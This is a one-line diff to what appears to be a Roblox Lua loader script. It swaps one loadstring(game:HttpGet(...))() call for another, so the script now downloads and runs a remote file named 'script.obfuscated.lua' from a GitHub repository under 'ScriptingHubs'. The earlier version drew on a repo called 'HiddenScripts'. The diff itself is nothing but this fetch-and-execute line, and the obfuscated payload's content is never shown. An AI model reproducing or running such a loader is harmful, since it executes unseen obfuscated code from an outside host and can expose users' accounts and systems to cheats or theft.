@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/ScriptingHubs/HiddenScripts/refs/heads/main/paosoakkw.txt"))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ScriptingHubs/sendo/refs/heads/main/script.obfuscated.lua%20(1).txt"))()
